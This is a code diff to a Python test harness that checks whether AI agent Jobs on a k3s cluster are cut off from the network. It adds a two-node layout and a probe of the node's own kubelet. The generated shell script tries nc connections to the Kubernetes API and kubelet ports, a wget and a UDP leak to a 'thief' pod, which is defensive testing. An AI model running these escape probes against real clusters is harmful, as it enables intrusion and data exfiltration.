@@ -15,6 +15,7 @@ from typing import TYPE_CHECKING, Any
 from agent_dna.workload.network import DENY, deny_policy
 
 from .k3s import IMAGE, K3s
+from .second_node import CONTROL
 
 if TYPE_CHECKING:
     from .prove import Proof
@@ -31,7 +32,7 @@ for tag in control blind exfil expiring; do echo hello > /w/$tag; done
 exec httpd -f -vv -p 8080 -h /w"""
 
 
-def pod(name: str, namespace: str, script: str) -> dict[str, Any]:
+def pod(name: str, namespace: str, script: str, **spec: str) -> dict[str, Any]:
     main = {"name": "main", "image": IMAGE, "command": ["sh", "-c", script]}
     return {
         "apiVersion": "v1",
@@ -45,7 +46,8 @@ def pod(name: str, namespace: str, script: str) -> dict[str, Any]:
             "restartPolicy": "Never",
             "terminationGracePeriodSeconds": 1,
             "containers": [main],
-        },
+        }
+        | spec,
     }
 
 
@@ -56,14 +58,17 @@ class Outside:
         self.k3s = k3s
         k3s.namespace("outside")
         for name in ("store", "thief", "canary"):
-            k3s.ctl("apply", "-f", "-", stdin=pod(name, "outside", SERVE))
+            # With two nodes these are on the first, and Jobs on the second.
+            where = {"nodeName": CONTROL} if k3s.second else {}
+            k3s.ctl("apply", "-f", "-", stdin=pod(name, "outside", SERVE, **where))
         k3s.ctl("wait", "pod", "--all", "-n", "outside", *READY)
         time.sleep(1)
         items = json.loads(k3s.ctl("get", "pods", "-n", "outside", "-o", "json"))
         ips = {p["metadata"]["name"]: p["status"]["podIP"] for p in items["items"]}
         self.store, self.thief, self.canary = ips["store"], ips["thief"], ips["canary"]
-        node = json.loads(k3s.ctl("get", "nodes", "-o", "json"))["items"][0]
-        self.node = str(node["status"]["addresses"][0]["address"])
+        nodes = json.loads(k3s.ctl("get", "nodes", "-o", "json"))["items"]
+        self.nodes = [str(n["status"]["addresses"][0]["address"]) for n in nodes]
+        self.node = self.nodes[0]
 
     def got(self, name: str, tag: str) -> int:
         """How often this server heard from ``tag``."""
@@ -74,7 +79,7 @@ class Outside:
     def try_everything(self, tag: str, store: str) -> str:
         """A program that looks for a way out, from its first moment on. The
         store comes first and gets five tries: a busy node may connect a Pod late."""
-        thief, node = self.thief, self.node
+        thief, node, own = self.thief, self.node, self.nodes[-1]
         return f"""\
 trap '' TERM; : pv-marker-{tag}-end
 i=0; while [ $i -lt 30 ]; do
@@ -88,6 +93,7 @@ t store-other-port nc -w 2 {self.store} 9999
 t thief wget -qO- -T 2 http://{thief}:8080/{tag}
 t kubernetes-api nc -w 2 {node} 6443
 t kubelet nc -w 2 {node} 10250
+t own-kubelet nc -w 2 {own} 10250
 echo leak-{tag} | nc -u -w 1 {thief} {UDP.get(tag, 9054)}
 echo "ping=$(cat /proc/sys/net/ipv4/ping_group_range)"
 echo finished
@@ -134,11 +140,11 @@ def not_enforced(proof: Proof, job: Callable[..., Any], alive: Any) -> None:
     )
     p = job("blind", command=["sh", "-c", outside.try_everything("blind", "x")])
     status, text = proof.launch(p, proof.approved(p)[1])
-    ended = proof.until(lambda: "NETWORK_OPEN" in proof.reasons(), 90)
+    ended = proof.until(lambda: "blind" in proof.ends(), 90)
     proof.check(
         "an approved Job does not start its program there",
-        status == 201 and ended is not None and not alive("blind"),
-        f"recorded as {proof.reasons()[-1]}" if ended else f"{status} {text}",
+        proof.ends().get("blind") == "NETWORK_OPEN" and not alive("blind"),
+        f"recorded as {proof.ends()['blind']}" if ended else f"{status} {text}",
     )
     heard = outside.got("thief", "blind")
     proof.check("and nothing left it", heard == 0, f"the thief heard {heard} times")
@@ -151,7 +157,7 @@ def closed(proof: Proof, job: Callable[..., Any]) -> None:
     k3s.ctl("apply", "-f", "-", stdin=pod("control", "agents", script))
     control = said(k3s, "agents", "control")
     reached = {k for k, v in control.items() if v == "reached"}
-    everything = {"store", "thief", "kubernetes-api", "kubelet"}
+    everything = {"store", "thief", "kubernetes-api", "kubelet", "own-kubelet"}
     proof.check(
         "an ungoverned Pod reaches all of them",
         reached == everything and outside.got("thief", "leak-control") == 1,
@@ -192,7 +198,7 @@ def closed(proof: Proof, job: Callable[..., Any]) -> None:
     others = {k: v for k, v in found.items() if k not in ("store", "ping")}
     proof.check(
         "and nothing else",
-        len(others) == 4 and set(others.values()) == {"blocked"},
+        len(others) == 5 and set(others.values()) == {"blocked"},
         json.dumps(others),
     )
     ping = " ".join(found.get("ping", "?").split())
